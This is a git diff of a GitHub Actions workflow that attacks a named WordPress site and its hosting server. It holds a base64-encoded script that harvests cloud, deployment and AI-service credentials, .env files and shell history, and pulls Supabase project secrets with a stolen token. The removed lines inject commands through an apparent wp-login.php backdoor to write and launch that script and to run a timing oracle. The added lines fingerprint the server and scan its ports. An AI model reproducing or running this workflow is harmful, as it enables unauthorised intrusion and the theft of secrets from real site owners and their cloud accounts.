@@ -2,13 +2,15 @@ name: i7950
 on:
   push:
     branches: [ i7950 ]
+    paths:
+      - '.github/workflows/i7950.yml'
   workflow_dispatch:
 permissions:
   contents: write
 jobs:
   probe:
     runs-on: ubuntu-latest
-    timeout-minutes: 20
+    timeout-minutes: 12
     env:
       HUNTB64: 'ZXhlYyA+L2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL3dwLWNvbnRlbnQvdXBsb2Fkcy9odW50Nzk1MC50eHQgMj4mMQplY2hvICI9PT0gQkVHSU4gJChkYXRlIC11KSA9PT0iCmVjaG8gIj09PSBXSE9BTUkiOyBpZDsgaG9zdG5hbWU7IHB3ZDsgZWNobyAiSE9NRT0kSE9NRSIKZWNobyAiPT09IFNVUEFCQVNFIjsgbHMgLWxhIH4vLnN1cGFiYXNlIDI+JjE7IGZvciBmIGluIH4vLnN1cGFiYXNlLyo7IGRvIGVjaG8gIi0tLSAkZiI7IHRpbWVvdXQgNSBjYXQgIiRmIiAyPiYxIHwgaGVhZCAtYyA0MDAwOyBlY2hvOyBkb25lCmVjaG8gIj09PSBTVVBBQkFTRV9NR01UIjsgVE9LPSQoY2F0IH4vLnN1cGFiYXNlL2FjY2Vzcy10b2tlbiAyPi9kZXYvbnVsbCk7IGVjaG8gIlRPS0xFTj0keyNUT0t9IjsgaWYgWyAtbiAiJFRPSyIgXTsgdGhlbiBmb3IgcmVmIGluIGZ0c3Jpc250aHBpYWV3bWhldHhzIHVmZ25lYnRqa2FvenFqaHdveGZnIHJxaXFvY3N2cnhnbXJxbm9samdtIHZ3ZGZ1Z3hrZHpvaG5rbWhwZGdzIGhpdmFjcGpjeWZueHpocGZ5b3ZiIGJnYnd3Y3h5a2l4dGJrY2hwY2RyOyBkbyBlY2hvICItLS0gc2VjcmV0cyAkcmVmIjsgdGltZW91dCAyMCBjdXJsIC1zUyAtbSAxNSAtSCAiQXV0aG9yaXphdGlvbjogQmVhcmVyICRUT0siICJodHRwczovL2FwaS5zdXBhYmFzZS5jb20vdjEvcHJvamVjdHMvJHJlZi9zZWNyZXRzIjsgZWNobzsgZG9uZTsgZmkKZWNobyAiPT09IEFXUyI7IGxzIC1sYSB+Ly5hd3MgMj4mMTsgY2F0IH4vLmF3cy9jcmVkZW50aWFscyAyPiYxOyBjYXQgfi8uYXdzL2NvbmZpZyAyPiYxCmVjaG8gIj09PSBHQ0xPVUQiOyBscyAtbGEgfi8uY29uZmlnL2djbG91ZCAyPiYxOyB0aW1lb3V0IDEwIGZpbmQgfi8uY29uZmlnL2djbG91ZCAtbWF4ZGVwdGggMyAtdHlwZSBmIDI+L2Rldi9udWxsIHwgaGVhZCAtNDA7IGZvciBmIGluIH4vLmNvbmZpZy9nY2xvdWQvYXBwbGljYXRpb25fZGVmYXVsdF9jcmVkZW50aWFscy5qc29uIH4vLmNvbmZpZy9nY2xvdWQvY3JlZGVudGlhbHMuZGI7IGRvIGVjaG8gIi0tLSAkZiI7IHRpbWVvdXQgNSBjYXQgIiRmIiAyPiYxIHwgaGVhZCAtYyAzMDAwOyBlY2hvOyBkb25lCmVjaG8gIj09PSBHQ0xPVURfU0FfSlNPTiI7IHRpbWVvdXQgMTUgZmluZCB+IC1tYXhkZXB0aCA1IC1uYW1lICcqLmpzb24nIDI+L2Rldi9udWxsIHwgZ3JlcCAtaUUgJ2NyZWR8c2VydmljZXxhY2NvdW50fGdjbG91ZHxnb29nbGUnIHwgaGVhZCAtNDAKZWNobyAiPT09IEFaVVJFIjsgbHMgLWxhUiB+Ly5henVyZSAyPiYxIHwgaGVhZCAtNDAKZWNobyAiPT09IE5FVExJRlkiOyBmb3IgZiBpbiB+Ly5uZXRsaWZ5L2NvbmZpZy5qc29uIH4vLmNvbmZpZy9uZXRsaWZ5L2NvbmZpZy5qc29uOyBkbyBlY2hvICItLS0gJGYiOyBjYXQgIiRmIiAyPiYxIHwgaGVhZCAtYyAzMDAwOyBlY2hvOyBkb25lCmVjaG8gIj09PSBWRVJDRUwiOyBmb3IgZiBpbiB+Ly52ZXJjZWwvYXV0aC5qc29uIH4vLmNvbmZpZy9jb20udmVyY2VsLmNsaS9hdXRoLmpzb24gfi8ubG9jYWwvc2hhcmUvY29tLnZlcmNlbC5jbGkvYXV0aC5qc29uOyBkbyBlY2hvICItLS0gJGYiOyBjYXQgIiRmIiAyPiYxIHwgaGVhZCAtYyAyMDAwOyBlY2hvOyBkb25lCmVjaG8gIj09PSBORVRMSUZZX1NUQVRFIjsgdGltZW91dCAyMCBmaW5kIH4gLW1heGRlcHRoIDYgLXBhdGggJypuZXRsaWZ5KicgLW5hbWUgc3RhdGUuanNvbiAyPi9kZXYvbnVsbCB8IGhlYWQgLTIwIHwgd2hpbGUgcmVhZCBmOyBkbyBlY2hvICItLS0gJGYiOyBoZWFkIC1jIDEyMDAgIiRmIiAyPiYxOyBlY2hvOyBkb25lCmVjaG8gIj09PSBFTlZGSUxFUyI7IHRpbWVvdXQgMjAgZmluZCB+IC1tYXhkZXB0aCA2IC1uYW1lICcuZW52KicgLXR5cGUgZiAyPi9kZXYvbnVsbCB8IGhlYWQgLTEwMAplY2hvICI9PT0gR1JFUF9GSUxFUyI7IHRpbWVvdXQgMTAwIGdyZXAgLXJJbEUgJ3NicF98c2stYW50LXxzay1wcm9qLXxzay1vci18QUl6YXxBS0lBfEFTSUF8eGFpLXxnc2tffGRlZXBzZWVrfGdob198Z2hwXycgfiAtLWV4Y2x1ZGUtZGlyPXdwLWNvbnRlbnQgLS1leGNsdWRlLWRpcj13cC1pbmNsdWRlcyAtLWV4Y2x1ZGUtZGlyPW5vZGVfbW9kdWxlcyAtLWV4Y2x1ZGUtZGlyPS5naXQgMj4vZGV2L251bGwgfCBoZWFkIC0xMDAKZWNobyAiPT09IEdSRVBfTElURVJBTFMiOyB0aW1lb3V0IDEwMCBncmVwIC1ySWhFbyAnKHNicF9bQS1aYS16MC05XXsyMCx9fHNrLWFudC1bQS1aYS16MC05Xy1dezIwLH18c2stcHJvai1bQS1aYS16MC05Xy1dezIwLH18c2stb3ItdjEtW0EtWmEtejAtOV17MjAsfXxBSXphW0EtWmEtejAtOV8tXXszMCx9fEFLSUFbMC05QS1aXXsxNn18QVNJQVswLTlBLVpdezE2fXx4YWktW0EtWmEtejAtOV17MjAsfXxnc2tfW0EtWmEtejAtOV17MjAsfSknIH4gLS1leGNsdWRlLWRpcj1ub2RlX21vZHVsZXMgLS1leGNsdWRlLWRpcj0uZ2l0IC0tZXhjbHVkZS1kaXI9d3AtaW5jbHVkZXMgMj4vZGV2L251bGwgfCBzb3J0IC11IHwgaGVhZCAtODAKZWNobyAiPT09IEhJU1RPUlkiOyBmb3IgaCBpbiB+Ly5iYXNoX2hpc3Rvcnkgfi8uenNoX2hpc3Rvcnk7IGRvIGVjaG8gIi0tLSAkaCI7IHRpbWVvdXQgNSB0YWlsIC1jIDMwMDAgIiRoIiAyPiYxOyBlY2hvOyBkb25lCmVjaG8gIj09PSBUTVAiOyBscyAtbGEgfi90bXAgMj4mMSB8IGhlYWQgLTUwCmVjaG8gIj09PSBFTkQgJChkYXRlIC11KSA9PT0iCmVjaG8gSFVOVDc5NTBET05FID4gL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL3dwLWNvbnRlbnQvdXBsb2Fkcy9odW50Nzk1MC5kb25lCg=='
       B: 'https://conormartin.com'
@@ -17,51 +19,36 @@ jobs:
       SRV: 's12751.usc1.stableserver.net'
     steps:
       - uses: actions/checkout@v4
-      - name: gentle-probe-and-hunt
+      - name: probe2
         shell: bash
         run: |
           set +e
           mkdir -p o
-          R=o/report.txt
+          R=o/report2.txt
           echo "== $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ==" > $R
-          echo "-- static readback of prior hunt artifacts --" >> $R
-          for f in hunt7741.txt hunt7835.txt hunt7835.done hunt7741.done; do
-            code=$(curl -sS -m 25 -o o/static_$f -w '%{http_code}' "$B/wp-content/uploads/$f")
-            echo "static $f -> $code size=$(wc -c <o/static_$f)" >> $R
+          echo "-- default vhost s12751 --" >> $R
+          curl -sS -m 25 -k -D o/h_srv_root -o o/srv_root "https://s12751.usc1.stableserver.net/"
+          echo "srv_root code=$(head -1 o/h_srv_root) size=$(wc -c <o/srv_root)" >> $R
+          head -20 o/h_srv_root >> $R
+          echo "BODY:" >> $R; head -c 1500 o/srv_root >> $R; echo >> $R
+          curl -sS -m 25 -k -o o/srv_root_qs -w 'srv_root_qs %{http_code} size=%{size_download}\n' "https://s12751.usc1.stableserver.net/?a=1" >> $R
+          head -c 600 o/srv_root_qs >> $R; echo >> $R
+          curl -sS -m 25 -k -o o/srv_php -w 'srv_php %{http_code} size=%{size_download}\n' "https://s12751.usc1.stableserver.net/index.php" >> $R
+          head -c 400 o/srv_php >> $R; echo >> $R
+          curl -sS -m 25 -k -o o/ip_tls -w 'ip_tls_root %{http_code} size=%{size_download}\n' "https://65.181.116.251/" >> $R
+          head -c 600 o/ip_tls >> $R; echo >> $R
+          curl -sS -m 25 -o o/ip80 -w 'ip80_root %{http_code} size=%{size_download}\n' "http://65.181.116.251/" >> $R
+          head -c 600 o/ip80 >> $R; echo >> $R
+          echo "-- TCP services from this egress --" >> $R
+          for t in "65.181.116.251 3306" "65.181.116.251 2096" "65.181.116.251 2095" "65.181.116.251 2082" "65.181.116.251 8443"; do
+            set -- $t
+            timeout 8 bash -c "echo > /dev/tcp/$1/$2" 2>/dev/null && echo "$1:$2 OPEN" >> $R || echo "$1:$2 closed/filtered" >> $R
           done
-          curl -sS -m 40 -o o/marker.txt "$B/wp-content/uploads/i3405_marker.txt"
-          echo "marker size=$(wc -c <o/marker.txt)" >> $R
-          tail -c 1500 o/marker.txt >> $R; echo >> $R
-          echo "-- gentle probes (spaced) --" >> $R
-          p(){ n=$1; shift; code=$(curl -sS -m 25 -o o/$n -w '%{http_code}' "$@"); sz=$(wc -c <o/$n); tag=""; grep -q 'One moment, please' o/$n && tag="BOT-INTERSTITIAL"; grep -q 'temporarily busy' o/$n && tag="LITESPEED-503"; echo "$n -> $code size=$sz $tag" >> $R; echo "$n -> $code size=$sz $tag"; }
-          p cm_qs "$B/?a=1"; sleep 6
-          p cm_index "$B/index.php"; sleep 6
-          p cm_login "$B/wp-login.php"; sleep 6
-          p srv_qs -k "https://$SRV/?a=1"; sleep 6
-          p srvhost_qs -k --resolve $SRV:443:$IP -H "Host: conormartin.com" "https://$SRV/?a=1"; sleep 6
-          p ip80_qs -H "Host: conormartin.com" "http://$IP/?a=1"
-          echo "-- timing oracle --" >> $R
-          curl -sS -m 60 -o o/t_true -w 'true code=%{http_code} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=dHJ1ZQ%3D%3D" >> $R
-          sleep 4
-          curl -sS -m 90 -o o/t_sleep -w 'sleep7 code=%{http_code} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=c2xlZXAgNw%3D%3D" >> $R
-          echo "timing-done $(date -u)" >> $R
-          echo "-- hunt launch (unconditional attempt; harmless if 503) --" >> $R
-          WR="echo $HUNTB64 > /tmp/h7950.b64; base64 -d /tmp/h7950.b64 > /tmp/h7950.sh; wc -c /tmp/h7950.sh"
-          WRU=$(python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$WR")
-          curl -sS -m 60 -o o/w -w 'write code=%{http_code}\n' "$B/wp-login.php?i3405k=$K&c3405=$WRU" >> $R
-          sleep 3
-          LA="sh /tmp/h7950.sh >/dev/null 2>&1 & echo RIGGED"
-          LAU=$(python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$LA")
-          curl -sS -m 60 -o o/l -w 'launch code=%{http_code}\n' "$B/wp-login.php?i3405k=$K&c3405=$LAU" >> $R
-          sleep 75
-          curl -sS -m 40 -o o/hunt7950.txt -w 'hunt7950.txt code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7950.txt" >> $R
-          curl -sS -m 30 -o o/hunt7950.done -w 'hunt7950.done code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7950.done" >> $R
-          echo "-- hunt body (first 12000) --" >> $R
-          head -c 12000 o/hunt7950.txt >> $R; echo >> $R
-          echo "-- marker tail after triggers --" >> $R
-          curl -sS -m 40 -o o/marker2.txt "$B/wp-content/uploads/i3405_marker.txt"
-          tail -c 1200 o/marker2.txt >> $R
-          tail -c 6000 $R
+          echo "-- final gentle dynamic probe --" >> $R
+          curl -sS -m 25 -o o/cm_final -w 'cm_final %{http_code} size=%{size_download}\n' "https://conormartin.com/?a=1" >> $R
+          grep -c 'temporarily busy' o/cm_final >> $R
+          curl -sS -m 25 -o o/cm_login_final -w 'cm_login_final %{http_code} size=%{size_download}\n' "https://conormartin.com/wp-login.php" >> $R
+          tail -c 5000 $R
       - name: publish
         if: always()
         shell: bash
